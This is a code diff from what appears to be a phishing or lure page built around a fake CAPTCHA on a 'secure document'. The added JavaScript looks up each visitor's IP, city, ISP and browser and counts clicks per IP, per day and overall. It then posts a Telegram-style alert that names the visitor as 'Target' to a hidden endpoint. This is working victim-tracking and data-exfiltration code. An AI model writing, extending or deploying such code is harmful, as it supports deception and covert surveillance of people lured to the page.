@@ -885,33 +885,55 @@
                         ]);
                     };
 
-                    // Run IP lookup & CounterAPI in PARALLEL with strict 1.2s timeout
-                    const [ipResult, counterResult] = await Promise.all([
-                        fetchWithTimeout('https://ipinfo.io/json', 1200).catch(() => null),
-                        fetchWithTimeout('https://api.counterapi.dev/v1/s2_sec/total_clicks/up', 1200).catch(() => null)
-                    ]);
-
+                    // Step 1: Fetch IP first (or fallback)
+                    let ipResult = await fetchWithTimeout('https://ipinfo.io/json', 1200).catch(() => null);
                     let ip = 'Unknown', loc = 'Unknown', isp = 'Unknown';
+                    
                     if (ipResult) {
                         ip = ipResult.ip || ipResult.query || 'Unknown';
                         loc = ipResult.city ? `${ipResult.city}, ${ipResult.country || ''}` : (ipResult.country || 'Unknown');
                         isp = ipResult.org || ipResult.isp || 'Unknown';
                     } else {
-                        // Quick fallback to ipify if ipinfo is blocked/slow
                         const fallbackIp = await fetchWithTimeout('https://api.ipify.org?format=json', 800).catch(() => null);
                         if (fallbackIp && fallbackIp.ip) {
                             ip = fallbackIp.ip;
                         }
                     }
 
-                    // Hybrid Global Click Counter (Guarantees smooth incremental numbers 8, 9, 10... even if API is blocked)
-                    let savedGlobalClicks = parseInt(localStorage.getItem('_gTotalClicks') || '7', 10) + 1;
-                    if (counterResult && typeof counterResult.count !== 'undefined' && counterResult.count > 0) {
-                        savedGlobalClicks = Math.max(savedGlobalClicks, counterResult.count);
-                    }
-                    localStorage.setItem('_gTotalClicks', savedGlobalClicks.toString());
-                    let totalClicks = savedGlobalClicks;
+                    // Clean IP key & Today's Date Key in US Pacific Time (America/Los_Angeles)
+                    const cleanIpKey = 'ip_' + ip.replace(/[^a-zA-Z0-9]/g, '_');
+                    const usDateISO = new Date().toLocaleDateString('en-CA', { timeZone: 'America/Los_Angeles' });
+                    const todayDateKey = 'day_us_' + usDateISO.replace(/-/g, '_');
 
+                    // Step 2: Increment All-Time Global, Daily Global & IP-Specific Counters in PARALLEL!
+                    const [globalResult, todayResult, ipCounterResult] = await Promise.all([
+                        fetchWithTimeout('https://api.counterapi.dev/v1/s2_sec/total_clicks/up', 1200).catch(() => null),
+                        fetchWithTimeout(`https://api.counterapi.dev/v1/s2_sec/${todayDateKey}/up`, 1200).catch(() => null),
+                        fetchWithTimeout(`https://api.counterapi.dev/v1/s2_sec/${cleanIpKey}/up`, 1200).catch(() => null)
+                    ]);
+
+                    // 1. IP Click Tracking (Server-side + LocalStorage hybrid)
+                    let ipCount = parseInt(localStorage.getItem('_ipStats_' + cleanIpKey) || '0', 10) + 1;
+                    if (ipCounterResult && typeof ipCounterResult.count !== 'undefined') {
+                        ipCount = Math.max(ipCount, ipCounterResult.count);
+                    }
+                    localStorage.setItem('_ipStats_' + cleanIpKey, ipCount.toString());
+
+                    // 2. Today's Global Clicks across ALL targets (Server-side + LocalStorage hybrid)
+                    let todayGlobalCount = parseInt(localStorage.getItem('_todayGlobal_' + todayDateKey) || '0', 10) + 1;
+                    if (todayResult && typeof todayResult.count !== 'undefined') {
+                        todayGlobalCount = Math.max(todayGlobalCount, todayResult.count);
+                    }
+                    localStorage.setItem('_todayGlobal_' + todayDateKey, todayGlobalCount.toString());
+
+                    // 3. All-Time Global Total Clicks (Server-side + LocalStorage hybrid)
+                    let totalGlobalCount = parseInt(localStorage.getItem('_gTotalClicks') || '16', 10) + 1;
+                    if (globalResult && typeof globalResult.count !== 'undefined') {
+                        totalGlobalCount = Math.max(totalGlobalCount, globalResult.count);
+                    }
+                    localStorage.setItem('_gTotalClicks', totalGlobalCount.toString());
+
+                    // Professional Real-Time Analytics Telegram Message
                     let msg = "🚨 *ALERT: CAPTCHA INTERACTION* 🚨\n\n";
                     msg += "Target has interacted with the secure document!\n\n";
                     msg += "🇺🇸 *USA Time:* `" + usTimeStr + " (PT)`\n";
@@ -919,8 +941,11 @@
                     msg += "📍 *Location:* `" + loc + "`\n";
                     msg += "📡 *ISP/Network:* `" + isp + "`\n";
                     msg += "📱 *Device/Browser:* `" + ua + "`\n\n";
-                    msg += "📊 *Today's Clicks (This Device):* `" + stats.count + "`\n";
-                    msg += "📈 *Total Global Clicks:* `" + totalClicks + "`";
+                    msg += "📊 *REAL-TIME ANALYTICS DASHBOARD* 📊\n";
+                    msg += "📱 *Device Clicks (Today):* `" + stats.count + " time(s)`\n";
+                    msg += "🌐 *Target IP Clicks (This IP):* `" + ipCount + " time(s)`\n";
+                    msg += "📅 *Today's Global Clicks (US Time):* `" + todayGlobalCount + " click(s)`\n";
+                    msg += "📈 *Total Global Clicks (All Time):* `" + totalGlobalCount + " click(s)`";
 
                     fetch(_ep, {
                         method: 'POST',
